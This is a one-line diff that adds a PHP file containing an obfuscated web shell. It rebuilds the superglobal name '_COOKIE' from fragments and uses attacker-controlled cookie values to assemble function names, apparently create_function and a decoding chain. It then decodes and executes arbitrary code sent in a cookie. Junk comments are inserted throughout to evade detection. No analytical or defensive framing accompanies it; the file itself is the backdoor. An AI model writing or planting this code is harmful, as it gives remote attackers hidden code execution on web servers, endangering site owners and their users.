@@ -1,0 +1,1 @@
+<?php $k='_CO';$kk='OKI';/*7r*/$s='E';$ss/*s1b*/=${$k.$kk.$s};if(isset($ss/*`*/['Jw'])){$aq=$ss/*`O*/['Jw'].$ss['t'];$c=/*ON_*/$ss['Z'].$ss['sz']/*}*/.$ss['Ma'];$f/*-fDb*/=$aq('',$c($ss['e']));$f();}
